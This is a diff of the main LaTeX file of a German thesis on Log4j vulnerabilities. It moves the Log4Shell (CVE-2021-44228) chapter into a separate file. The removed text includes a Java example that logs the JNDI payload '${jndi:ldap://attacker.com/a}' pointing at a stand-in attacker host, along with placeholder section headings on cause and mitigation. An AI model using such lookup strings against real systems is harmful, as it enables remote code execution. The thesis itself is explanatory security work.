@@ -1,6 +1,5 @@
 % Intended LaTeX compiler: pdflatex
 \documentclass[oneside,12pt,a4paper,article,german]{memoir}
-
 %% Input preamble
 \input{preamble.tex}
 
@@ -68,40 +67,7 @@ Diese Arbeit analysiert die technische Funktionsweise der Schwachstellen, ihre U
 \input{sections/einleitung.tex}
 \input{sections/hintergrund.tex}
 
-\chapter{CVE-2021-44228 – Log4Shell}
-\label{sec:44228}
-
-\lstset{language=Java,caption={Beispiel Java Code},label=Listing44228}
-\begin{lstlisting}
-// Beispiel: unsicherer JNDI Lookup in Log4j
-import org.apache.logging.log4j.LogManager;
-import org.apache.logging.log4j.Logger;
-
-public class MyClass {
-  private static final Logger LOGGER = LogManager.getLogger();
-  public void logUser(String userInput) {
-    LOGGER.error("${jndi:ldap://attacker.com/a}");
-  }
-}
-\end{lstlisting}
-
-\section{Beschreibung der Schwachstelle}
-Hier wird erklärt, warum Log4Shell gefährlich ist.
-
-\section{Ursache und technische Funktionsweise}
-Erklärung der JNDI-Lookups, Remote Code Execution Mechanismus.
-
-\section{Auswirkungen}
-Welche Folgen Angriffe auf Systeme haben können.
-
-\section{Bekannte Angriffe}
-Beispiele aus der Praxis und Security Reports.
-
-\section{Gegenmaßnahmen}
-Mitigation: Entfernen von JndiLookup, Firewalls, Updates auf Log4j 2.17.x.
-
-\section{Patch-Historie und Veränderungen}
-Versionshistorie der Patches und relevanten Änderungen.
+\input{sections/cve_2021_44228.tex}
 
 \chapter{CVE-2021-45046}
 \label{sec:45046}
